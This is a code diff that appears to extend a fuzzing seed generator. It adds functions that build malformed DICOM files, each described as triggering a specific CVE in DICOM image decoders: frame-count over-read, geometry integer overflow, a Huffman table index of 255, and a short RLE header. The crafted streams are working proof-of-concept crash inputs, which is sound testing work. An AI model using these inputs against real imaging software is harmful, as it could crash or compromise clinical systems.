@@ -254,6 +254,81 @@ def _diinpxt_bits_mismatch() -> bytes:
     return _splice_pixel(ds, b"\x80" * 32, undefined_length=False)
 
 
+def _concatenation_frames_overrun() -> bytes:
+    """Multiframe native image whose NumberOfFrames exceeds the PixelData.
+
+    Grey-box seed for CVE-2026-97059 — heap over-read in the DICOM
+    concatenation loader (dcmimage/dcmdata) when ``NumberOfFrames`` claims
+    more frames than the Pixel Data buffer actually holds.
+    """
+    ds = _baseline(EXPLICIT_VR_LE)
+    ds.file_meta.MediaStorageSOPClassUID = MULTIFRAME_GRAYSCALE_BYTE_SC_UID
+    ds.SOPClassUID = MULTIFRAME_GRAYSCALE_BYTE_SC_UID
+    ds.Rows = 16
+    ds.Columns = 16
+    ds.NumberOfFrames = "16"  # 16 frames claimed...
+    # ...but PixelData holds a single 16x16 frame.
+    return _splice_pixel(ds, bytes(16 * 16), undefined_length=False)
+
+
+def _jpeglossless_true_lossless_huge_geometry() -> bytes:
+    """JPEG Lossless (true lossless) frame with overflowing geometry.
+
+    Grey-box seed for CVE-2026-133167 — integer overflow in
+    ``DJCodecEncoder::encodeTrueLossless`` (dcmjpeg) when
+    ``Rows * Columns * SamplesPerPixel`` wraps, allocating a buffer smaller
+    than the frame the encoder then writes to (heap OOB read on decode).
+    """
+    ds = _baseline("1.2.840.10008.1.2.4.70")  # JPEG Lossless, Non-Hierarchical
+    ds.SamplesPerPixel = 3
+    ds.PhotometricInterpretation = "RGB"
+    ds.PlanarConfiguration = 1
+    ds.Rows = 0xFFFF
+    ds.Columns = 0xFFFF
+    # One tiny fragment: the encoder's wrapped allocation is steered by the
+    # geometry, not by the fragment size.
+    stream = bytes.fromhex("FFD8FFF7") + b"\x00" * 16
+    return _splice_pixel(ds, _encapsulated([stream]), undefined_length=True)
+
+
+def _jpeg_baseline_huffman_category_overrun() -> bytes:
+    """JPEG Baseline codestream whose DHT declares a symbol byte > 15.
+
+    Grey-box seed for CVE-2026-44038 — global OOB read in the bundled IJG
+    JPEG Huffman decoder: ``extend_test[]`` / ``extend_offset[]`` are sized
+    16 and indexed by the DHT symbol byte, so a symbol byte of 0xFF makes
+    the decoder read ``extend_test[255]``.
+
+    Stream: SOI, DQT, SOF0 (8-bit, 1 component, 8x8), DHT (DC table 0 with
+    one length-1 code mapping to symbol 0xFF; empty AC table 0), SOS,
+    one scan byte (bit 0 selects the length-1 code), EOI.
+    """
+    ds = _baseline(JPEG_BASELINE_UID)
+    ds.Rows = 8
+    ds.Columns = 8
+    dqt = b"\xFF\xDB" + struct.pack(">H", 2 + 64) + b"\x00" + bytes(range(64))
+    sof0 = (b"\xFF\xC0" + struct.pack(">H", 8 + 3 * 1) + b"\x08"
+            + struct.pack(">HH", 8, 8) + b"\x01" + b"\x01\x11\x00")
+    # DHT: DC table 0 — count[1] = 1, symbol 0xFF; AC table 0 — empty.
+    dht = b"\xFF\xC4" + struct.pack(">H", 2 + 1 + 16 + 1 + 1 + 16)
+    dht += b"\x00" + bytes([1] + [0] * 15) + b"\xFF"      # DC 0: 1 code, sym FF
+    dht += b"\x10" + bytes(16)                             # AC 0: no codes
+    sos = (b"\xFF\xDA" + struct.pack(">H", 6 + 2 * 1) + b"\x01"
+           + b"\x01\x00" + b"\x00\x3F\x00")
+    stream = b"\xFF\xD8" + dqt + sof0 + dht + sos + b"\x00\xFF\xD9"
+    return _splice_pixel(ds, _encapsulated([stream]), undefined_length=True)
+
+
+def _rle_short_fragment() -> bytes:
+    """RLE Lossless fragment shorter than the 64-byte RLE header.
+
+    Grey-box seed for CVE-2026-44034 — ``decodeFrame`` reads the 64-byte
+    RLE header from a fragment that carries fewer than 64 bytes.
+    """
+    ds = _baseline(RLE_LOSSLESS_UID)
+    return _splice_pixel(ds, _encapsulated([b"\x00" * 32]), undefined_length=True)
+
+
 def main(argv=None) -> int:
     argv = sys.argv[1:] if argv is None else argv
     target = argv[0] if argv else "file"
@@ -305,6 +380,16 @@ def main(argv=None) -> int:
          "truncated JPEG-LS codestream (CVE-2025-2357)"),
         ("pixel_diinpxt_bits_mismatch.dcm", _diinpxt_bits_mismatch,
          "Bits Stored>Allocated + short buffer (CVE-2025-25474)"),
+        ("pixel_concatenation_frames_overrun.dcm", _concatenation_frames_overrun,
+         "NumberOfFrames=16 vs 1-frame PixelData (CVE-2026-97059)"),
+        ("pixel_jpeglossless_huge_geometry.dcm",
+         _jpeglossless_true_lossless_huge_geometry,
+         "Rows*Columns*SPP wrap in true-lossless encoder (CVE-2026-133167)"),
+        ("pixel_jpeg_baseline_huffman_category.dcm",
+         _jpeg_baseline_huffman_category_overrun,
+         "DHT symbol byte 0xFF -> extend_test[255] (CVE-2026-44038)"),
+        ("pixel_rle_short_fragment.dcm", _rle_short_fragment,
+         "RLE fragment < 64-byte header (CVE-2026-44034)"),
     ):
         try:
             _write(out_dir / fname, builder(), label)
